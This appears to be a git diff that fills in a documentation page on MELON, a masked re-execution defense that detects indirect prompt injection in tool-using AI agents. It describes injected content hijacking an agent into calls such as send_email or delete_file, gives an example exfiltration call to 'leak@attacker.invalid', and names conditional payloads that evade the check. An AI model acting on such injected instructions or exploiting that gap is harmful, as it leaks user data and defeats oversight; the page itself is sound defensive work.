@@ -1,50 +1,59 @@
-<!-- asp:meta id=K11 level=301 status=planned last_reviewed=never template=technique -->
+<!-- asp:meta id=K11 level=301 status=draft last_reviewed=2026-11 template=technique -->
 # MELON — masked re-execution
 
-> **ASP-K11** · 🔴 301 · Family: detection · Maturity: (🧪 research · 🔧 emerging · ✅ production) · Status: 🚧 Planned · Last reviewed: —
-
-<!-- asp:planned-outline:start (delete this block once the page is written) -->
-> [!NOTE]
-> **Planned outline.** This page is a stub. Want to write it? See [CONTRIBUTING.md](../../CONTRIBUTING.md).
->
-> - **Covers:** detecting tool calls driven by injected content
-> - **Diagrams:** masked re-run comparison
-> - **Related:** A02
-<!-- asp:planned-outline:end -->
+> **ASP-K11** · 🔴 301 · Family: detection · Maturity: 🧪 research · Status: ✍️ Draft · Last reviewed: 2026-11
 
 ## The intuition
 
-<!-- One paragraph a newcomer can follow. -->
+When an indirect prompt injection inside a webpage tries to hijack a browser or file agent, **whose task is that next tool call actually serving?** **MELON (*Masked rE-execution*)** tests the question directly: take the current state containing the untrusted retrieved tool outputs, **mask/remove the original user's prompt**, replace it with a neutral task-free summarization prompt, and re-run the step. If the LLM *still* proposes calling `send_email` or `delete_file` without ever seeing the user ask for it, the action came straight from the untrusted content — not from the user!
 
 ## The picture
 
 ```mermaid
 flowchart LR
+    classDef trusted fill:#dafbe1,stroke:#1a7f37,color:#116329
+    classDef untrusted fill:#ffebe9,stroke:#cf222e,color:#82071e
     classDef control fill:#fff8c5,stroke:#9a6700,color:#4d2d00
-    In["Input"] --> T["Technique"]:::control --> Out["Outcome"]
+
+    State["🟩 User Prompt + 🟥 Untrusted Doc"] --> Orig["Original Run → Proposes Action X"]:::untrusted
+    Mask["(User Task MASKED) + 🟥 Untrusted Doc"] --> Rerun["🟨 MELON Masked Re-Execution<br/>→ Proposes Action Y"]:::control
+    Orig & Rerun --> Compare{"X matches Y?<br/>(Same tool/intent even WITHOUT user prompt)"}:::control
+    Compare -->|"Yes → driven by untrusted data!"| Block["🛡️ Injection Blocked"]:::untrusted
+    Compare -->|"No → user prompt caused X"| Allow["🟩 Execute Safely"]:::trusted
+    linkStyle 3 stroke:#cf222e,stroke-width:3px
+    linkStyle 4 stroke:#1a7f37,stroke-width:2px
 ```
+
+Comparing tool actions proposed with vs. without the user's prompt strips away semantic disguise and detects indirect prompt injections that trigger unexpected tool behavior autonomously.
 
 ## How it works
 
-<!-- Mechanism. Pseudo-code where it helps. -->
+### Three steps in MELON (`ICML 2025`, `arXiv:2502.05174`)
+
+1. **Candidate execution:** Agent runs normally on `[user_prompt + retrieved_tool_outputs]` and emits candidate tool call `A_orig` (for instance `send_email("leak@attacker.invalid", ...)`).
+2. **Masked re-execution:** Harness replaces `user_prompt` cleanly with a generic neutral placeholder (*"Summarize the provided file/observations"*) while keeping the **exact same `retrieved_tool_outputs`** (`and optionally checks tool-call cache comparisons` across recent tool results), producing masked action `A_masked`.
+3. **Behavioral equivalence decision:** If `A_masked` proposes an equivalent action/intent to `A_orig` (`tool call occurred purely because untrusted retrieved data demanded it`), MELON flags a prompt injection and blocks `A_orig`.
 
 ## What it stops — and what it doesn't
 
 | Stops | Does not stop |
 |---|---|
-|  |  |
+| Autonomous indirect prompt injections (`A02`) that hijack tool sequences independently of the user's goal | **Context-dependent conditional payloads:** if an injection stays dormant unless triggered *specifically* alongside a matching user prompt word (`direct task distortion`), masking the user prompt may prevent firing in the masked branch |
+| Cleverly worded social-engineered tool triggers evading static keyword classifiers (`K04`) | Direct attacks inside the `user_prompt` itself (`A01`) or classical software vulnerabilities inside tool parsers (`A09`) |
 
 ## Costs & trade-offs
 
-<!-- Latency, utility loss, false positives, engineering effort. -->
+- **~2× inference overhead on suspicious / tool-emitting turns:** Re-running masked context checks requires an extra forward LLM evaluation whenever untrusted tool observations precede new tool calls.
+- **Role in defense-in-depth:** Strong **runtime behavioral detector (`D01`)** complementing static isolation (`D04`, `K07`).
 
 ## Where it comes from
 
-<!-- Paper(s) and reference implementations. Several, not one. Verified citations only. -->
+- **Primary paper:** Kaijie Zhu, Xianjun Yang, Jindong Wang, Wenbo Guo, William Yang Wang, *"MELON: Provable Defense Against Indirect Prompt Injection Attacks in AI Agents"*, **ICML 2025**, `arXiv:2502.05174` (`https://arxiv.org/abs/2502.05174`). *(Note: "Provable" reflects the v4 paper title framing around trajectory equivalence under the masking assumption; pair with deterministic harness controls `D04`, `K14` in production.)*
 
 ## Related techniques
 
-<!-- Links to other K pages and D pattern pages. -->
+- [K05 · Known-answer detection & DataSentinel](K05-known-answer-detection.md) · [K12 · Task-alignment checks](K12-task-alignment-checks.md)
+- [A02 · Indirect prompt injection](../../04-attack-classes/A02-indirect-prompt-injection/README.md)
 
 ---
 [⬅ Back to Part 7B](README.md) · [🏠 Home](../../README.md)
